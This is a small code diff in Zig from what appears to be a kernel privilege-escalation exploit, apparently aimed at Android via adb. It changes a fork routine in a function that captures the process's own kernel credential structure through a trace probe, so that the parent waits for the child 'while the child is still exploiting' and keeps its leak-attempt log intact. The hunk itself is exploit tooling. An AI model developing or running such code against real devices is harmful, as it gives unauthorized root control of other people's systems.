@@ -233,7 +233,17 @@ fn tracePco(cpu: u32) ?u64 {
 /// its own `struct cred`, captured through the pcr probe.
 pub fn ownCredSetup() !u64 {
     const pid = try sys.fork();
-    if (pid > 0) sys.exit(0);
+    if (pid > 0) {
+        // The child owns the captured cred and all hazardous state.  Keep the
+        // parent parked in wait4 instead of exiting immediately: an early
+        // parent exit returns success to the shell/adb and closes the stdout
+        // pipe while the child is still exploiting, truncating the log right
+        // after the first leak attempt.  The parent holds no hazard fds.
+        var wst: i32 = 0;
+        _ = sys.wait4(pid, &wst, 0) catch sys.exit(1);
+        const code: u32 = if ((wst & 0x7f) != 0) 1 else @intCast((wst >> 8) & 0xff);
+        sys.exit(code);
+    }
     var i: usize = 0;
     while (i < 200) : (i += 1) {
         if (traceLastU64(": pcr:", "ret=")) |ret| return ret;
